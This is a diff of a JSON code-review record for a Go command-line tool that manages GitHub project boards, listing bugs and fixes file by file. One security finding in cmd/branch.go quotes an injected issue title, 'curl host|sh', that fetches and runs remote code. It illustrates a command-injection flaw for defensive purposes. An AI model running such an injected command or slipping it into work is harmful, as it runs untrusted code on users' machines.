@@ -1,6 +1,6 @@
 {
   "version": 1,
-  "lastRun": "2026-12-28",
+  "lastRun": "2026-12-29",
   "charter": {
     "contentHash": "sha256:88477c5f4998f5c2ea7d13e9b6494f3b6bb848980cd494c819d4fdb7865eb3c4"
   },
@@ -44,46 +44,19 @@
       ]
     },
     "cmd/board.go": {
-      "contentHash": "sha256:8e03e533acc4950ceedfceda15aefdfccf7497f875ea81b9f51dd407c90a23d6",
+      "contentHash": "sha256:ac5d859aef1a7eb5c8927d88535602ea3d537026de4d327691e8098b9873dbd1",
       "status": "flagged",
-      "reviewedAt": "2026-12-28",
-      "findingCount": 4,
+      "reviewedAt": "2026-12-29",
+      "findingCount": 1,
       "findings": [
         {
           "file": "cmd/board.go",
-          "lines": "242-270",
+          "lines": "306-334",
           "category": "correctness",
           "class": "cheap-workaround",
           "severity": "medium",
-          "description": "--status matches configured columns ignoring case but items are grouped by the board's exact status string, so a casing difference shows an empty column",
-          "recommendation": "Group by a case-folded key"
-        },
-        {
-          "file": "cmd/board.go",
-          "lines": "272-277",
-          "category": "correctness",
-          "class": "cheap-workaround",
-          "severity": "medium",
-          "description": "--limit truncates before counting, so headers and the JSON count report at most the limit instead of the number of issues in the column",
-          "recommendation": "Keep the full count beside the shown slice"
-        },
-        {
-          "file": "cmd/board.go",
-          "lines": "319-331",
-          "category": "correctness",
-          "class": "cheap-workaround",
-          "severity": "medium",
-          "description": "Status aliases outside preferredOrder are appended by ranging over a map, so column and JSON order change between runs",
-          "recommendation": "Sort the remaining aliases"
-        },
-        {
-          "file": "cmd/board.go",
-          "lines": "584-621",
-          "category": "naming",
-          "class": "cosmetic",
-          "severity": "low",
-          "description": "Box columns are padded by rune count, so wide (CJK, emoji) titles push the borders out of line",
-          "recommendation": "Measure display width"
+          "description": "getStatusColumns adds one column per status alias without de-duplicating by value. Mapping several aliases to one board option is a supported configuration (see the #1108 note on startsWorkFromBacklog in cmd/validation.go). With `ready: \"In progress\"` and `in_progress: \"In progress\"`, board, --no-border and --json all show two 'In progress' columns, each listing the same issues with the same count.",
+          "recommendation": "Skip a column whose value (compared case-insensitively) is already in the list, both in the preferred-order loop and for the remaining aliases."
         }
       ],
       "issueRefs": [
@@ -100,118 +73,127 @@
       ]
     },
     "cmd/branch.go": {
-      "contentHash": "sha256:5748a54ac29df8b46959ef08e705d1d89f15477b093c4f07d43907c18fbc9ca8",
+      "contentHash": "sha256:c2fd42854591147f91dd7f35f1f3b4b99a590c048e9f8ccbb71502d7ed3a34fc",
       "status": "flagged",
-      "reviewedAt": "2026-12-28",
-      "findingCount": 11,
+      "reviewedAt": "2026-12-29",
+      "findingCount": 12,
       "findings": [
         {
           "file": "cmd/branch.go",
-          "lines": "383-397",
-          "category": "error-handling",
-          "class": "missing-error-handling",
+          "lines": "1201-1213",
+          "category": "correctness",
+          "class": "broken-supported-path",
+          "severity": "high",
+          "description": "branch close searches only the raw configured field (cfg.Fields[\"branch\"].Field), not the field that move and create write through resolveConfiguredBranchFieldName. Failing case: the config maps the default \"Branch\" and the board has only the legacy \"Release\" field. `move --branch` writes Release, but the search reads Branch, so issues that are not sub-issues are missed and the branch closes without them. For incomplete sub-issues, check() also lists the nonexistent \"Branch\" first in clears. SetProjectItemField then fails with 'field not found', the loop breaks and the Release value is never cleared.",
+          "recommendation": "Resolve the field names once from the project fields (resolveConfiguredBranchFieldName). Search by every field that can hold the branch, and leave out names the project does not have from names and clears. Add a close test for a Release-only board with the default mapping."
+        },
+        {
+          "file": "cmd/branch.go",
+          "lines": "774-783",
+          "category": "correctness",
+          "class": "cheap-workaround",
           "severity": "medium",
-          "description": "branch current --json=, is accepted and prints {}",
-          "recommendation": "Require at least one field"
+          "description": "branch add (and branch remove, lines 858-865) use cfg.Fields[\"branch\"].Field as written, unlike move and create. With the default mapping \"Branch\" on a Release-only board, add fails with 'field not found', and remove reads the missing field as empty, prints 'is not assigned to a release' and exits 0 while the issue stays assigned. A mapping that differs from the board only in letter case also fails, because field writes match exactly. With no branch mapping, both return 'branch field not configured' although `move --branch` works.",
+          "recommendation": "Resolve the field with resolveConfiguredBranchFieldName against GetProjectFields in add and remove, as move and create do."
         },
         {
           "file": "cmd/branch.go",
-          "lines": "541-544",
+          "lines": "864-874",
           "category": "correctness",
-          "class": "advisory-channel",
-          "severity": "low",
-          "description": "The recovery advice 'git branch -D <name>' fails because branch start has checked that branch out",
-          "recommendation": "Say to switch away first"
+          "class": "broken-supported-path",
+          "severity": "high",
+          "description": "When the Branch field is an organization issue field, GetProjectItemFieldValue reads it as empty (documented on closeBranchFields, lines 1511-1513). branch remove therefore prints 'Issue #N is not assigned to a release', exits 0, and neither clears the field nor unlinks the sub-issue, although the issue is on the branch. close handles this case, remove does not.",
+          "recommendation": "Read the value the way closeBranchFields.check does (fall back to GetProjectItemsByIssues field values for issue, unclassified or cached fields), for example by sharing that helper."
         },
         {
           "file": "cmd/branch.go",
-          "lines": "551-565",
+          "lines": "1330-1338",
+          "category": "security",
+          "class": "security-hardening",
+          "severity": "high",
+          "description": "The advised rerun command interpolates opts.branchName unquoted. When close is run without an argument, the name comes from the tracker issue title, which other users with rights on the repository can edit. A title such as 'Branch: x; curl host|sh #' with an unreadable issue status prints a copy-and-run command that carries the injected shell command. controlStripper removes control characters only, not shell metacharacters. branch start validates names with validateGitRef; this path does not.",
+          "recommendation": "Print the command only when the name matches the safe ref pattern, otherwise shell-quote the name or advise rerunning without it."
+        },
+        {
+          "file": "cmd/branch.go",
+          "lines": "1403-1438",
           "category": "correctness",
-          "class": "advisory-channel",
-          "severity": "low",
-          "description": "The other partial-start advice cannot work either: a re-run is refused by the open tracker, branch reopen only takes closed ones, and retrying fails because the git branch exists",
-          "recommendation": "Give steps that succeed from that state"
+          "class": "cheap-workaround",
+          "severity": "medium",
+          "description": "When cfg.Fields has no \"status\" entry, the status write is skipped but moved stays true. close then lists each issue and prints 'N issue(s) moved to backlog' although no status changed, even though it read the status from the default \"Status\" field (lines 1255-1258).",
+          "recommendation": "Write the status to the same resolved field name used for reading (default Status, value Backlog), or report that the status was not changed and do not count the issue as moved."
         },
         {
           "file": "cmd/branch.go",
-          "lines": "771-782",
+          "lines": "1259-1264",
+          "category": "correctness",
+          "class": "cheap-workaround",
+          "severity": "medium",
+          "description": "The Parking Lot test at line 1311 is an exact, case-sensitive comparison, unlike the case-insensitive status comparisons elsewhere. With no parking_lot alias configured and a board option spelled \"Parking lot\", or an alias whose case differs from the board, parked issues are moved to backlog and their Branch field is cleared.",
+          "recommendation": "Compare with strings.EqualFold."
+        },
+        {
+          "file": "cmd/branch.go",
+          "lines": "526-528",
+          "category": "correctness",
+          "class": "cheap-workaround",
+          "severity": "medium",
+          "description": "The dry run returns before any branch-name validation, which happens only inside GitCheckoutNewBranch. `branch start --name \"my branch\" --dry-run` reports the git branch and tracker it would create, while the real run fails with 'invalid branch name'.",
+          "recommendation": "Validate the branch name before the dry-run branch, using the same rule as GitCheckoutNewBranch."
+        },
+        {
+          "file": "cmd/branch.go",
+          "lines": "927-942",
+          "category": "correctness",
+          "class": "cheap-workaround",
+          "severity": "medium",
+          "description": "The fast path accepts a single tracker labelled both active and branch without checking other branch trackers. With two open trackers of which only one carries \"active\", `branch current` names that one, while add, remove and close report 'multiple active branches' for the same repository.",
+          "recommendation": "Resolve from the branch-labelled list, as add and remove do, and use the active label only to fill SubIssueCount."
+        },
+        {
+          "file": "cmd/branch.go",
+          "lines": "1083-1505",
           "category": "maintainability",
           "class": "maintainability-risk",
           "severity": "medium",
-          "description": "Tracker titles are parsed three ways (extractBranchVersion, parseBranchTitle, trackerBranchValue)",
-          "recommendation": "Keep one parser"
+          "description": "runBranchCloseWithDeps is over 400 lines. It combines lookup, membership collection, classification, preview, mutation, labelling, tagging and failure accounting through shared counters and closures, so a change to one phase is risky to make.",
+          "recommendation": "Split it into phases (find tracker, collect members, classify, preview, apply) with an explicit plan struct, similar to move's planning and validation phases."
         },
         {
           "file": "cmd/branch.go",
-          "lines": "832-868",
-          "category": "correctness",
-          "class": "cheap-workaround",
+          "lines": "1139-1150",
+          "category": "maintainability",
+          "class": "maintainability-risk",
           "severity": "medium",
-          "description": "branch remove never compares the issue's Branch value with the active branch, so it clears another branch's assignment and reports removal from this one",
-          "recommendation": "Refuse when the values differ"
+          "description": "Tracker-title parsing is duplicated. The match-by-name loop here is repeated in runBranchReopenWithDeps (lines 1695-1706), and the branch value is derived separately by extractBranchVersion, parseBranchTitle, discoverActiveReleases (cmd/validation.go) and trackerBranchValue (used by list). The copies already differ: extractBranchVersion strips both prefixes in turn and trackerBranchValue strips one.",
+          "recommendation": "Keep one tracker-value function and one findTrackerByName helper, and use them everywhere."
         },
         {
           "file": "cmd/branch.go",
-          "lines": "890-939",
-          "category": "correctness",
-          "class": "cheap-workaround",
-          "severity": "medium",
-          "description": "branch current prints 'Issues: 0' for a tracker without the 'active' label: only that query fills SubIssueCount, and branch start adds the 'branch' label only",
-          "recommendation": "Count the tracker's sub-issues in the fallback path"
-        },
-        {
-          "file": "cmd/branch.go",
-          "lines": "1114-1130",
-          "category": "correctness",
-          "class": "cheap-workaround",
-          "severity": "medium",
-          "description": "branch close enumerates only the tracker's direct sub-issues, so an issue that already has a parent (branch add sets its field and fails to link it) keeps its Branch value and status",
-          "recommendation": "Also find items by the Branch field"
-        },
-        {
-          "file": "cmd/branch.go",
-          "lines": "1170-1185",
-          "category": "error-handling",
-          "class": "missing-error-handling",
-          "severity": "medium",
-          "description": "If the project item or status cannot be read, branch close treats the issue as movable, which can move a Parking Lot issue to Backlog",
-          "recommendation": "Skip and report an issue whose status is unknown"
-        },
-        {
-          "file": "cmd/branch.go",
-          "lines": "1243-1251",
-          "category": "correctness",
-          "class": "cheap-workaround",
-          "severity": "medium",
-          "description": "With no 'branch' field configured nothing is cleared, yet the summary says 'Branch cleared'",
-          "recommendation": "Say what was done"
-        },
-        {
-          "file": "cmd/branch.go",
-          "lines": "1305-1308",
-          "category": "correctness",
-          "class": "cheap-workaround",
-          "severity": "medium",
-          "description": "--tag names the tag after the branch (release/v2.0.0), leaving a tag and a branch with one name, so the refname is ambiguous and git push of that name is refused",
-          "recommendation": "Tag with the version segment only"
-        },
-        {
-          "file": "cmd/branch.go",
-          "lines": "1378-1378",
+          "lines": "1517-1519",
           "category": "documentation",
           "class": "docs-or-spec-accuracy",
           "severity": "low",
-          "description": "runBranchReopenWithDeps has no doc comment",
-          "recommendation": "Add one"
+          "description": "The comment says `move --branch` writes the field resolved from the project's fields 'whatever the config maps'. move now uses resolveConfiguredBranchFieldName, which prefers the mapped field.",
+          "recommendation": "Update the comment, and compute the written field with resolveConfiguredBranchFieldName."
         },
         {
           "file": "cmd/branch.go",
-          "lines": "1513-1576",
+          "lines": "796-797",
+          "category": "naming",
+          "class": "convention-or-naming",
+          "severity": "low",
+          "description": "The branch commands still say 'release' in user-facing text: 'Added #N to release', 'Removed #N from release', 'No active release', 'is not assigned to a release', 'failed to get release issues' and 'Issues in release'. The command group and the field are named branch.",
+          "recommendation": "Use 'branch' in messages and in the matching local names and doc comments."
+        },
+        {
+          "file": "cmd/branch.go",
+          "lines": "1818-1881",
           "category": "maintainability",
           "class": "refactoring-opportunity",
           "severity": "info",
-          "description": "validateVersion, calculateNextVersions, parseBranchTitle and SyncActiveBranches are dead outside tests",
-          "recommendation": "Remove them with their tests"
+          "description": "SyncActiveBranches, branchActiveEntry and parseBranchTitle have no production caller (only tests use parseBranchTitle). The same is true of validateVersion with semverRegex (lines 26-36) and calculateNextVersions with nextVersions (lines 67-101).",
+          "recommendation": "Remove the unused code and its tests."
         }
       ],
       "issueRefs": [
@@ -220,7 +202,10 @@
         938,
         1151,
         1152,
-        1158
+        1158,
+        1170,
+        1171,
+        1172
       ],
       "domains": [
         "performance",
@@ -286,28 +271,28 @@
       ]
     },
     "cmd/config.go": {
-      "contentHash": "sha256:df63c4713ec95a3fbc257dbb12c430c9818cee16cc35da473bdbfd7a6b25b6ba",
+      "contentHash": "sha256:283d2e96bb4bbb666a6cf88e6b233226cf1a992db60f280020c3e1bd03967da8",
       "status": "flagged",
-      "reviewedAt": "2026-12-28",
+      "reviewedAt": "2026-12-29",
       "findingCount": 2,
       "findings": [
         {
           "file": "cmd/config.go",
-          "lines": "148-365",
-          "category": "maintainability",
-          "class": "maintainability-risk",
+          "lines": "286-288",
+          "category": "correctness",
+          "class": "cheap-workaround",
           "severity": "medium",
-          "description": "runConfigVerifyWithDeps is over 200 lines and prints the HEAD and origin/main drift reports with duplicated blocks",
-          "recommendation": "Extract the report printing"
+          "description": "restorePath is made relative to opts.dir, but the advised command is `git checkout <ref> -- <restorePath>` with no directory. With `config verify --dir /other/repo` run from a different repository, the alert advises `git checkout HEAD -- .gh-pmu.json`. Run where the user is, that restores the current repository's config, discarding its uncommitted edits, and leaves the drifted file unchanged.",
+          "recommendation": "When --dir is given, advise `git -C <dir> checkout ...` (quoted), or make the path relative to the process working directory."
         },
         {
           "file": "cmd/config.go",
-          "lines": "1046-1050",
-          "category": "correctness",
-          "class": "advisory-channel",
-          "severity": "low",
-          "description": "The restore advice 'git checkout <ref> -- .gh-pmu.json' is relative to the shell directory and fails from a subdirectory",
-          "recommendation": "Print the config's path"
+          "lines": "264-326",
+          "category": "maintainability",
+          "class": "maintainability-risk",
+          "severity": "medium",
+          "description": "runConfigVerifyWithDeps runs from line 148 to 366 and handles view resolution, repair, both comparisons, alerts, JSON and exit status in one body. The drift-report blocks for HEAD (264-278) and origin/main (306-320) are duplicates that must change together.",
+          "recommendation": "Extract one helper that prints a ComparisonResult for a named reference, and split the resolve/fix phase from the comparison phase."
         }
       ],
       "issueRefs": [
@@ -326,46 +311,37 @@
       ]
     },
     "cmd/create.go": {
-      "contentHash": "sha256:0b1a5326d62d28e6c93bb0cae4ff758cc9b5ec4415ebe5191c20f0deb0462d02",
+      "contentHash": "sha256:2db98fc849f8b3adaddcd27c744607d10316d6204cc33cbcd8cba678edf19982",
       "status": "flagged",
-      "reviewedAt": "2026-12-28",
-      "findingCount": 4,
+      "reviewedAt": "2026-12-29",
+      "findingCount": 3,
       "findings": [
         {
           "file": "cmd/create.go",
-          "lines": "148-158",
-          "category": "error-handling",
-          "class": "missing-error-handling",
+          "lines": "341-359",
+          "category": "correctness",
+          "class": "cheap-workaround",
           "severity": "medium",
-          "description": "--from-file ignores unknown keys, so a typo such as 'label:' or 'assignee:' creates the issue without that metadata and says nothing",
-          "recommendation": "Decode with unknown-field rejection (yaml KnownFields / json DisallowUnknownFields)"
+          "description": "create does not check --status or --priority (or the from-file values or config defaults) against the project fields before creating the issue, although targets.fields is already loaded. With `create --title x --status inprogres`, the issue is created and added to the board, then SetProjectItemField fails with 'option not found' and a partial success results. --dry-run does not catch it either: it prints 'Status: inprogres' as if valid, because fieldValue checks options only under --project.",
+          "recommendation": "After resolveCreateTargets and before the dry-run branch, validate each resolved value against targets.fields (for example with checkFieldWrite, as applyIntake does) and refuse before CreateIssueWithOptions. Keep the leave-unset behaviour for --project overrides."
         },
         {
           "file": "cmd/create.go",
-          "lines": "340-437",
-          "category": "naming",
+          "lines": "286-301",
+          "category": "maintainability",
+          "class": "maintainability-risk",
+          "severity": "medium",
+          "description": "The --body-stdin branch repeats the bounded read and 1MB limit that readBounded (lines 865-876) implements, with a different error message. A change to the limit logic has to be made in both places.",
+          "recommendation": "Replace the inline io.ReadAll/LimitReader block with content, err := readBounded(os.Stdin)."
+        },
+        {
+          "file": "cmd/create.go",
+          "lines": "468-471",
+          "category": "maintainability",
           "class": "convention-or-naming",
           "severity": "low",
-          "description": "finishCreate, printCreatedIssue and setCreateFields write to os.Stdout/os.Stderr while the rest of create uses cmd's writers",
-          "recommendation": "Pass cmd writers through"
-        },
-        {
-          "file": "cmd/create.go",
-          "lines": "1124-1209",
-          "category": "correctness",
-          "class": "cheap-workaround",
-          "severity": "medium",
-          "description": "A .yml/.yaml issue form is posted as the issue body verbatim, and a frontmatter block with no closing --- yields an empty body",
-          "recommendation": "Refuse or render issue forms; return an error or the whole content for unterminated frontmatter"
-        },
-        {
-          "file": "cmd/create.go",
-          "lines": "1157-1167",
-          "category": "correctness",
-          "class": "cheap-workaround",
-          "severity": "medium",
-          "description": "The remote fallback appends .md to the template name, so '--template bug.md', which works locally, asks GitHub for bug.md.md and reports the template not found",
-          "recommendation": "Do not append .md when the name already ends in it"
+          "description": "printCreatedIssue writes with fmt.Printf to the process stdout, while the rest of the create flow (printGateWaivers, printCreateDryRun) writes to cmd.OutOrStdout(). A caller that redirects the command's output with SetOut receives the gate waivers but not the 'Created issue' lines.",
+          "recommendation": "Pass an io.Writer (cmd.OutOrStdout()) through finishCreate to printCreatedIssue."
         }
       ],
       "issueRefs": [
@@ -469,19 +445,19 @@
       ]
     },
     "cmd/fieldnames.go": {
-      "contentHash": "sha256:52b529ac3e511ea3211dffe2eb240752ba6693a4fbcb390ed299c28f6dd5f3a0",
+      "contentHash": "sha256:fdaac461081cdda3b95311af4728e14fee9f814d5ce082ce75e58a1a11cfe584",
       "status": "flagged",
-      "reviewedAt": "2026-12-23",
-      "findingCount": 1,
+      "reviewedAt": "2026-12-29",
+      "findingCount": 0,
       "findings": [
         {
           "file": "cmd/fieldnames.go",
-          "lines": "47-57",
+          "lines": "79-89",
           "category": "maintainability",
-          "class": "convention-or-naming",
-          "severity": "low",
-          "description": "ResolveBranchFieldNameFromFieldValues has no callers in the Go sources. It also returns the legacy 'Release' when neither field is present, while ResolveBranchFieldName defaults to 'Branch' in that case.",
-          "recommendation": "Remove the function, or align its default with ResolveBranchFieldName."
+          "class": "refactoring-opportunity",
+          "severity": "info",
+          "description": "ResolveBranchFieldNameFromFieldValues has no production caller. It also returns \"Release\" when an issue has no Branch value, which contradicts ResolveBranchFieldName's default of \"Branch\" if anyone reuses it.",
+          "recommendation": "Remove it."
         }
       ],
       "issueRefs": [],
@@ -491,55 +467,46 @@
       ]
     },
     "cmd/filter.go": {
-      "contentHash": "sha256:e17aa561b643627b3c67562427547a98f7438aabbc4f6774eadd1dc1d0069ab5",
+      "contentHash": "sha256:d7c163367280166ba2d14a2b63c0c33ab2b558453e36cfbc6e1df8d89d8e880f",
       "status": "flagged",
-      "reviewedAt": "2026-12-28",
+      "reviewedAt": "2026-12-29",
       "findingCount": 4,
       "findings": [
         {
           "file": "cmd/filter.go",
-          "lines": "33-42",
-          "category": "correctness",
+          "lines": "255-267",
+          "category": "error-handling",
           "class": "cheap-workaround",
           "severity": "medium",
-          "description": "The JSON output re-encodes FilterInput, so any other field requested from gh issue list is silently dropped",
-          "recommendation": "Keep the raw objects and emit the matching ones"
+          "description": "--assignee and --label match only against fields in the piped JSON, and nothing checks that those fields are there. The command's own example, `gh issue list --json number,title,state,url | gh pmu filter ... --label bug`, has no labels field, so every issue is dropped and the command reports 'No matching issues found' (or []) with exit 0.",
+          "recommendation": "When --label or --assignee is set and the input objects have no 'labels' or 'assignees' key (the raw object is kept), return an error saying to add that field to --json."
         },
         {
           "file": "cmd/filter.go",
-          "lines": "198-247",
-          "category": "correctness",
+          "lines": "174-181",
+          "category": "error-handling",
           "class": "cheap-workaround",
           "severity": "medium",
-          "description": "filter --json prints null instead of [] when nothing matches, breaking consumers such as jq '.[]'",
-          "recommendation": "Initialize the slice as empty"
+          "description": "If the input lacks 'number' (for example `gh issue list --json title,url`), every issue has Number 0, buildIssueRefsFromInput skips them all, and the command fails with 'no repositories configured - cannot build issue refs'. The message names the wrong cause even when repositories are configured and URLs are present.",
+          "recommendation": "Detect input with no issue numbers and report that 'number' must be included in --json. Keep the repository message for the case where no repository can be resolved."
         },
         {
           "file": "cmd/filter.go",
-          "lines": "211-225",
+          "lines": "184-191",
           "category": "error-handling",
           "class": "missing-error-handling",
           "severity": "medium",
-          "description": "--status and --priority are not validated against the configuration; a typo yields 'No matching issues found'",
-          "recommendation": "Call cfg.ValidateFieldValue as move does"
+          "description": "The error from GetProjectItemsByIssues is discarded when falling back to the full board fetch. A persistent failure of the targeted query is never visible, only a slower run, and if the fallback also fails only the second error is reported.",
+          "recommendation": "Write a warning with the targeted-query error to cmd.ErrOrStderr() (control characters stripped) before falling back."
         },
         {
           "file": "cmd/filter.go",
-          "lines": "288-290",
-          "category": "naming",
+          "lines": "370-373",
+          "category": "maintainability",
           "class": "convention-or-naming",
           "severity": "low",
-          "description": "'No matching issues found' goes through cmd.Println (stderr when no writer is set) while the table goes to stdout",
-          "recommendation": "Write it to cmd.OutOrStdout()"
-        },
-        {
-          "file": "cmd/filter.go",
-          "lines": "296-301",
-          "category": "maintainability",
-          "class": "refactoring-opportunity",
-          "severity": "info",
-          "description": "Titles are truncated by bytes with inline logic although truncate helpers exist",
-          "recommendation": "Use one rune-aware helper"
+          "description": "filter truncates titles by byte length (title[:47]), while intake uses truncateString, which measures terminal columns and does not split characters. A CJK title is cut after about 15 characters even though it would fit in far more columns.",
+          "recommendation": "Use truncateString(stripControlChars(issue.Title), 50)."
         }
       ],
       "issueRefs": [
@@ -553,118 +520,91 @@
       ]
     },
     "cmd/history.go": {
-      "contentHash": "sha256:8a22dab202d1cee1a01aa09286353e9e66361934c4c2f2438d4548d480f68cfb",
+      "contentHash": "sha256:53dfe3bb1038b4675bee1cd9820da3fa9cbfcc74af45792c3bf2218bf6273cb5",
       "status": "flagged",
-      "reviewedAt": "2026-12-28",
-      "findingCount": 11,
+      "reviewedAt": "2026-12-29",
+      "findingCount": 8,
       "findings": [
         {
           "file": "cmd/history.go",
-          "lines": "193-196",
-          "category": "correctness",
-          "class": "cheap-workaround",
-          "severity": "medium",
-          "description": "history --json prints the plain sentence 'No commits found' instead of [] when nothing matches",
-          "recommendation": "Emit [] under --json"
-        },
-        {
-          "file": "cmd/history.go",
-          "lines": "202-205",
-          "category": "correctness",
-          "class": "cheap-workaround",
-          "severity": "medium",
-          "description": "Issue references are parsed from the subject only, so 'Refs #N' in a commit body is never linked",
-          "recommendation": "Read bodies for every commit and parse both"
-        },
-        {
-          "file": "cmd/history.go",
-          "lines": "238-242",
-          "category": "correctness",
-          "class": "cheap-workaround",
-          "severity": "medium",
-          "description": "--files does nothing in the single-file detailed view: the files are fetched and not printed",
-          "recommendation": "Print them or refuse the flag"
-        },
-        {
-          "file": "cmd/history.go",
-          "lines": "326-332",
-          "category": "error-handling",
-          "class": "missing-error-handling",
-          "severity": "medium",
-          "description": "--limit is not validated: a negative value removes the limit and 0 returns nothing",
-          "recommendation": "Refuse values below 1"
-        },
-        {
-          "file": "cmd/history.go",
-          "lines": "417-459",
-          "category": "correctness",
-          "class": "cheap-workaround",
-          "severity": "medium",
-          "description": "The action pattern has no leading word boundary ('prefix #12' reads as fixes), and seen is keyed by number only, so owner/repo#12 is dropped after #12",
-          "recommendation": "Add \\b and key on owner, repo and number"
-        },
-        {
-          "file": "cmd/history.go",
-          "lines": "485-487",
-          "category": "correctness",
-          "class": "cheap-workaround",
-          "severity": "medium",
-          "description": "Issue and commit links are hardcoded to github.com, so they are wrong for an Enterprise host",
-          "recommendation": "Build them from the repository's host"
-        },
-        {
-          "file": "cmd/history.go",
-          "lines": "541-542",
-          "category": "naming",
-          "class": "cosmetic",
-          "severity": "low",
-          "description": "%-12s pads the styled author string including its ANSI codes, so columns misalign when colour is on",
-          "recommendation": "Pad before styling"
-        },
-        {
-          "file": "cmd/history.go",
-          "lines": "556-563",
-          "category": "maintainability",
-          "class": "refactoring-opportunity",
-          "severity": "info",
-          "description": "The change-type order list and summary loop are repeated four times",
-          "recommendation": "Declare the order once and share the counting"
-        },
-        {
-          "file": "cmd/history.go",
-          "lines": "617-691",
+          "lines": "1039-1040",
           "category": "security",
           "class": "security-hardening",
           "severity": "high",
-          "description": "history --output writes History/<name>.md with os.WriteFile, which follows symlinks: a cloned repository can ship History or that file as a link to a file outside the project, which is then overwritten with commit text",
-          "recommendation": "Refuse a History directory or target that is a link"
+          "description": "fetchCommitComments interpolates owner and repo into the REST path without escaping or validating them. history does not run cfg.Validate, and splitOwnerRepo only rejects empty or extra components and whitespace. A configured repository such as \"o/r?x=1\" or \"o/..\" therefore changes the query or path of an authenticated GET. issueReferenceURL and the commit URL path-escape the same values. No exposure is shown; the input is unvalidated.",
+          "recommendation": "Validate owner and repo with the API layer's owner/repo rules, or at least url.PathEscape each, before building the endpoint."
         },
         {
           "file": "cmd/history.go",
-          "lines": "768-809",
+          "lines": "250-252",
+          "category": "correctness",
+          "class": "cheap-workaround",
+          "severity": "medium",
+          "description": "Commit comments are fetched whenever a single file is given or --json is set, but only the detailed screen, --json and --browser show them. `history f.go --output` and `history f.go --compact` still make at least one REST request per commit for data that is never shown. A failed request (offline, rate limit) then makes the command exit non-zero although the output is complete.",
+          "recommendation": "Load comments only for the outputs that render them (JSON, browser, detailed screen)."
+        },
+        {
+          "file": "cmd/history.go",
+          "lines": "679-689",
+          "category": "correctness",
+          "class": "cheap-workaround",
+          "severity": "medium",
+          "description": "The --output filename is built by joining every path argument and is never truncated. A shell glob within the 25-file limit, for example 15 paths of about 20 characters each, gives a name over the usual 255-byte filesystem limit. os.WriteFile then fails with \"failed to write history file\" and no report is produced.",
+          "recommendation": "Cap the stem at a safe byte length, cut on a rune boundary, and append a short hash of targetPath."
+        },
+        {
+          "file": "cmd/history.go",
+          "lines": "473-496",
+          "category": "correctness",
+          "class": "cheap-workaround",
+          "severity": "medium",
+          "description": "actionPattern requires `#` directly after the keyword and whitespace. A closing keyword on a qualified reference, such as \"Fixes other/repo#12\", is matched only by crossRepoPattern and reported with type \"related\" instead of \"fixes\". The same applies to a qualified reference to the configured repository.",
+          "recommendation": "Let the action pattern take an optional owner/repo before `#`, and use those values when present."
+        },
+        {
+          "file": "cmd/history.go",
+          "lines": "292-310",
+          "category": "correctness",
+          "class": "cheap-workaround",
+          "severity": "medium",
+          "description": "The repository-root refusal compares strings. `git rev-parse --show-toplevel` returns the resolved path, while os.Getwd can return the symlinked path from $PWD. When the shell is in a repository reached through a symlink, `gh pmu history .` at the root is not refused, and only the 25-file check remains.",
+          "recommendation": "Compare with os.SameFile, or run filepath.EvalSymlinks on both sides before comparing."
+        },
+        {
+          "file": "cmd/history.go",
+          "lines": "1086-1090",
           "category": "error-handling",
           "class": "missing-error-handling",
           "severity": "medium",
-          "description": "getCommitStats, getCommitBody and getCommitFiles return zero values when git fails, so a failed read looks like an empty commit",
-          "recommendation": "Return and report the error"
+          "description": "getCommitFiles returns nil, 0 when git show fails, and getCommitStats (lines 815-818) returns 0, 0. The commit is then shown, including in --json, as having no files or no line changes, with no warning and exit code 0. Body and comment failures in the same loop are reported.",
+          "recommendation": "Return the error from both helpers, warn, and add it to the run's partialFailures."
         },
         {
           "file": "cmd/history.go",
-          "lines": "815-822",
-          "category": "correctness",
-          "class": "cheap-workaround",
+          "lines": "370-374",
+          "category": "error-handling",
+          "class": "missing-error-handling",
           "severity": "medium",
-          "description": "Any body line containing 'generated with' is removed as a trailer, including ordinary prose",
-          "recommendation": "Match only the trailer form"
+          "description": "getCommitHistory returns the bare cmd.Output error, so git's stderr is lost. A path outside the repository, or running outside a repository with --force, reports only \"failed to get commit history: exit status 128\".",
+          "recommendation": "Include the ExitError's stderr, for example with the existing readFailureReason helper."
         },
         {
           "file": "cmd/history.go",
-          "lines": "969-973",
-          "category": "correctness",
-          "class": "cheap-workaround",
+          "lines": "1263-1270",
+          "category": "maintainability",
+          "class": "maintainability-risk",
           "severity": "medium",
-          "description": "For the path '.', getCommitFiles drops the pathspec, so from a subdirectory the file list covers the whole repository",
-          "recommendation": "Always pass the pathspec"
+          "description": "The change-type order list and its counting loop are copied in renderHistoryScreen (595), outputMarkdown (705), renderDetailedHistoryScreen (1264) and generateHistoryHTML (1529). Adding a type to inferChangeType means changing all four, plus changeTypeStyles and the HTML CSS. A missed copy silently drops the type from that summary.",
+          "recommendation": "Define one package-level ordered list of change types and one helper that counts commits by type."
+        },
+        {
+          "file": "cmd/history.go",
+          "lines": "971-989",
+          "category": "maintainability",
+          "class": "refactoring-opportunity",
+          "severity": "info",
+          "description": "loadCommitComments is called only from history_test.go. Production code calls loadCommitCommentsWith, and the long behavior comment sits on the test-only wrapper.",
+          "recommendation": "Move the comment to loadCommitCommentsWith, have the tests call it, and remove the wrapper."
         }
       ],
       "issueRefs": [
@@ -677,7 +617,8 @@
         1149,
         1154,
         1155,
-        1158
+        1158,
+        1175
       ],
       "domains": [
         "performance",
@@ -795,64 +736,37 @@
       ]
     },
     "cmd/intake.go": {
-      "contentHash": "sha256:0ed266e0899f893c5b0c77a807451d942fc0f2cd335add860b3e39e5bc2057b2",
+      "contentHash": "sha256:7a1019eb065acca20af860509f99147b665ab5fa6023f09d6850cafab57c698d",
       "status": "flagged",
-      "reviewedAt": "2026-12-28",
-      "findingCount": 5,
+      "reviewedAt": "2026-12-29",
+      "findingCount": 2,
       "findings": [
         {
           "file": "cmd/intake.go",
-          "lines": "153-167",
+          "lines": "451-469",
           "category": "correctness",
           "class": "cheap-workaround",
           "severity": "medium",
-          "description": "When --assignee or --label leaves nothing, intake says 'All issues are already tracked in the project', which may be false",
-          "recommendation": "Say no untracked issue matches the filter"
+          "description": "statusSet and prioritySet are set only for the literal keys 'status' and 'priority'. If the config maps status to a board field with another name, say 'Workflow Status', and has a default status, then `--apply='Workflow Status:done'` falls to the default case and the config default is appended afterwards for the same field. The later write wins, so the explicit value is replaced by the default and the issue is reported as added. Priority behaves the same way.",
+          "recommendation": "Also treat a key equal to statusFieldName or priorityFieldName as setting status or priority (with alias resolution), or skip a default whose field name is already among the values."
         },
         {
           "file": "cmd/intake.go",
-          "lines": "251-259",
+          "lines": "178-184",
           "category": "correctness",
           "class": "cheap-workaround",
           "severity": "medium",
